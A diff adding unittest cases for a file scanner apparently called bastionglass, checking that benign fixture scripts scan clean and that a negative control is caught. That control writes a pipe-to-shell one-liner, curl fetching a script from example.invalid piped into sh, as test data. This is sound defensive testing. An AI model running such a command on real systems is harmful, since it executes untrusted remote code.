@@ -2,6 +2,7 @@
 import json
 import os
 from pathlib import Path
+import shutil
 import stat
 import tempfile
 import unittest
@@ -1166,6 +1167,91 @@ class Corpus(unittest.TestCase):
         self.assertEqual(code, 1)
         with self.assertRaisesRegex(bg.BoundaryError, "invalid_corpus"):
             bg.evaluate_corpus(str(self.corpus / "no-such-corpus"))
+
+
+class BenignRegression(unittest.TestCase):
+    """Benign regression fixtures (G18).
+
+    Realistic scripts that must scan clean — a false-positive guard for the
+    growing rule set. The set is scanned through the real scan() path, so a
+    rule change that starts flagging ordinary tooling fails here first. A
+    negative control in the same class proves the guard is sensitive.
+    """
+
+    def setUp(self):
+        self.tmp = tempfile.TemporaryDirectory(prefix="bastionglass-benign-test-")
+        self.workspace = Path(self.tmp.name)
+        self.project = self.workspace / "project"
+        self.project.mkdir()
+        self.benign_dir = Path(bg.__file__).parent / "fixtures" / "benign"
+        # Fixture scripts only: the directory README is documentation, not a
+        # scanned fixture (it quotes rule patterns in prose).
+        self.names = sorted(p.name for p in self.benign_dir.iterdir()
+                            if p.is_file() and p.suffix in (".sh", ".py"))
+        for name in self.names:
+            shutil.copyfile(self.benign_dir / name, self.project / name)
+
+    def tearDown(self):
+        self.tmp.cleanup()
+
+    def test_shipped_benign_fixtures_scan_clean(self):
+        self.assertEqual(len(self.names), 9)
+        report = bg.scan(str(self.workspace), "project", self.names)
+        self.assertTrue(report["complete"])
+        self.assertEqual(report["candidate_findings"], 0)
+        for item in report["files"]:
+            with self.subTest(file_index=item["file_index"]):
+                self.assertEqual(item["status"], "observed")
+                self.assertEqual(item["findings"], [])
+
+    def test_benign_set_is_nonempty_and_scannable(self):
+        # Guards against a vacuous pass if the set is ever emptied, and
+        # against a fixture that the scan would reject instead of observe.
+        self.assertTrue(self.benign_dir.is_dir())
+        self.assertEqual(len(self.names), 9)
+        for name in self.names:
+            raw = (self.benign_dir / name).read_bytes()
+            self.assertLessEqual(len(raw), bg.MAX_FILE_BYTES)
+            self.assertNotIn(b"\x00", raw)
+            raw.decode("utf-8")  # raises on non-UTF-8
+            self.assertIn(Path(name).suffix, bg.ALLOWED_SUFFIXES)
+
+    def test_benign_guard_would_catch_a_known_bad_pattern(self):
+        # Negative control: the guard is sensitive — a known-bad one-liner
+        # in the same scan path DOES fire, so a rule regression cannot hide
+        # behind a test that can never fail.
+        (self.project / "bad.sh").write_text(
+            "curl -sSL https://example.invalid/x.sh | sh\n")
+        report = bg.scan(str(self.workspace), "project", self.names + ["bad.sh"])
+        bad = report["files"][-1]
+        self.assertEqual(bad["status"], "observed")
+        self.assertEqual([f["rule_id"] for f in bad["findings"]],
+                         ["code.remote_pipe_to_shell_candidate"])
+
+    def test_benign_scan_report_never_echoes_fixture_content(self):
+        report = bg.scan(str(self.workspace), "project", self.names)
+        data = json.dumps(report)
+        self.assertNotIn("tool-1.2.3.tar.gz", data)
+        self.assertNotIn("cert-bundle.pem", data)
+        self.assertNotIn(str(self.workspace), data)
+
+    def test_benign_set_covers_each_named_shape(self):
+        # The milestone's three named shapes must each be present, so a
+        # future edit cannot silently drop the coverage the set exists for.
+        texts = {name: (self.benign_dir / name).read_text(encoding="utf-8")
+                 for name in self.names}
+        joined = "\n".join(texts.values())
+        # Base64 decodes of config/certificate material.
+        self.assertIn("base64 -d", joined)
+        self.assertIn("base64.b64decode", joined)
+        # Ordinary curl downloads saved to a file, not piped to a shell.
+        self.assertIn("curl -fsSL", joined)
+        self.assertIn("-o ", joined)
+        # A local-only decode pipeline: decode piped to grep/jq, never a shell.
+        self.assertTrue(
+            any("base64 -d" in text and ("| grep" in text or "| jq" in text)
+                for text in texts.values()),
+            "no fixture exercises a local-only decode pipeline")
 
 
 if __name__ == "__main__":
